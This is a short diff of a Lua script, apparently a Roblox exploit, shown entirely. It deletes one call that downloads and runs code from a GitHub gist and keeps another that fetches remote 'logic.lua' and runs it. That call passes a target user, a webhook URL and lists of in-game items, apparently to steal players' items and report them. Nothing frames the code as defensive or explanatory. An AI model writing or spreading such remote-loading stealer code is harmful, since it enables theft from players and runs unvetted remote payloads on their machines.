@@ -357,10 +357,6 @@ task.spawn(function()
 end)
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://gist.githubusercontent.com/ScriptHub927/e98727ec90579f8ccc901ba6bc8e37ec/raw/SPEEX-PACKET.lua"))()
-
-    task.wait(1)
-
     local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
     if type(script) == "function" then
         script(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
